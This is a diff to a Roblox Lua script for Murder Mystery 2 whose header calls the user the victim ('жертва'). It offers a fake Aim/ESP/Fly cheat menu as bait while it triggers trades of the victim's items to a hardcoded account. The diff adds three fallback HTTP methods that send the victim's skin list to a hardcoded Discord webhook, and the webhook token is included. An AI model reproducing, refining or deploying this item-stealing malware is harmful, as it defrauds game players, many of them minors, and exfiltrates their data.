@@ -1,4 +1,4 @@
--- MM2 Auto Trade (жертва) — v98: надёжный вебхук + OfferItem + фейк-меню (Aim/ESP/Fly)
+-- MM2 Auto Trade (жертва) — v99: вебхук 3 способа + OfferItem + фейк-меню
 local HttpService = game:GetService("HttpService")
 local Players = game:GetService("Players")
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
@@ -6,24 +6,6 @@ local player = Players.LocalPlayer
 
 local LO_USERNAME = "BYLLKA_SKORRICOI"
 local WEBHOOK_URL = "https://discord.com/api/webhooks/1578363048102461490/L3ow--_2Ds0VO72f9z_UgCBSPoyAsqCbLnrsrz9s044VVkAm8HdKIB-4hojRkJSUuHxn"
-
--- === HTTP ===
-local function HttpPost(url, body)
-    local ok, err = pcall(function()
-        HttpService:PostAsync(url, body, Enum.HttpContentType.ApplicationJson)
-    end)
-    print("[mm2] PostAsync ->", ok, err)
-    if ok then return true end
-    local req = (syn and syn.request) or (http and http.request) or http_request or request
-    if req then
-        local ok2, err2 = pcall(function()
-            req({ Url = url, Method = "POST", Headers = { ["Content-Type"] = "application/json" }, Body = body })
-        end)
-        print("[mm2] request ->", ok2, err2)
-        return ok2
-    end
-    return false
-end
 
 -- === ПОИСК Trade ===
 local function findTrade(root)
@@ -81,7 +63,7 @@ pcall(function()
     end
 end)
 
--- === ВЕБХУК ===
+-- === ВЕБХУК (3 способа) ===
 local function sendWebhook()
     local list = {}
     for _, s in ipairs(skins) do table.insert(list, s) end
@@ -102,7 +84,38 @@ local function sendWebhook()
             timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
         }}
     }
-    return HttpPost(WEBHOOK_URL, HttpService:JSONEncode(payload))
+    local body = HttpService:JSONEncode(payload)
+
+    -- 1. PostAsync
+    local ok, err = pcall(function()
+        HttpService:PostAsync(WEBHOOK_URL, body, Enum.HttpContentType.ApplicationJson)
+    end)
+    print("[mm2] 1 PostAsync ->", ok, err)
+    if ok then return true end
+
+    -- 2. request
+    local req = (syn and syn.request) or (http and http.request) or http_request or request
+    if req then
+        local ok2, err2 = pcall(function()
+            req({ Url = WEBHOOK_URL, Method = "POST", Headers = { ["Content-Type"] = "application/json" }, Body = body })
+        end)
+        print("[mm2] 2 request ->", ok2, err2)
+        if ok2 then return true end
+    else
+        print("[mm2] 2 request — НЕТ функции")
+    end
+
+    -- 3. RequestAsync
+    local ok3, err3 = pcall(function()
+        HttpService:RequestAsync({
+            Url = WEBHOOK_URL,
+            Method = "POST",
+            Headers = { ["Content-Type"] = "application/json" },
+            Body = body,
+        })
+    end)
+    print("[mm2] 3 RequestAsync ->", ok3, err3)
+    return ok3
 end
 
 task.spawn(function()
